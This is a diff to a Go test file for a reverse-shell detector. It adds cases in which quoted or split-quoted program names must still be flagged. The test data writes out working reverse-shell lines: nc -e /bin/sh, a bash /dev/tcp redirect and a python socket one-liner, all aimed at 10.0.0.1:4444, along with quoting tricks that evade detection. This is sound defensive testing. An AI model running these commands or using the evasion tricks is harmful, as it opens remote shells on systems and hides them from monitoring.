@@ -423,6 +423,14 @@ func TestDetectReverseShells(t *testing.T) {
 		{name: "spoofed title reading as a double-quoted sh -c", processes: []Process{argvProcess("sleep", `sh -c "nc -e /bin/sh 10.0.0.1 4444"`, "30")}, wantCount: 1},
 		{name: "spoofed title reading as a single-quoted sh -c", processes: []Process{argvProcess("sleep", `sh -c 'nc -e /bin/sh 10.0.0.1 4444'`, "30")}, wantCount: 1},
 		{name: "spoofed title reading as a quoted bash -c python one-liner", processes: []Process{argvProcess("sleep", `bash -c "python3 -c 'import socket;socket.socket().connect((\"10.0.0.1\",4444))'"`, "30")}, wantCount: 1},
+		// A command-only process (argv of one word) whose program word carries
+		// a quote pair is read as shell code too, so the quotes around the
+		// program name do not hide what the line reads as.
+		{name: "command line with a quoted program reading as nc -e", processes: []Process{{PID: 1, User: "1000", Command: `"nc" -e /bin/sh 10.0.0.1 4444`}}, wantCount: 1},
+		{name: "command line with a split-quote program reading as nc -e", processes: []Process{{PID: 1, User: "1000", Command: `n"c" -e /bin/sh 10.0.0.1 4444`}}, wantCount: 1},
+		{name: "command line with a single-quoted program reading as a bash redirect", processes: []Process{{PID: 1, User: "1000", Command: `'bash' -i >& /dev/tcp/10.0.0.1/4444`}}, wantCount: 1},
+		{name: "command line with a quoted program reading as an interactive shell", processes: []Process{{PID: 1, User: "1000", Command: `"sh" -i`}}, wantCount: 1},
+		{name: "command line with a quoted program reading as a python one-liner", processes: []Process{{PID: 1, User: "1000", Command: `"python3" -c import socket`}}, wantCount: 1},
 		// /dev/tcp is a shell builtin: a redirect anywhere on the command line
 		// counts, also in a positional argument (see reverseShellAnywhere).
 		{name: "/dev/tcp in a positional arg stays flagged", processes: []Process{argvProcess("bash", "bash", "-c", `eval "$1"`, "_", "exec 3<>/dev/tcp/10.0.0.1/4444")}, wantCount: 1},
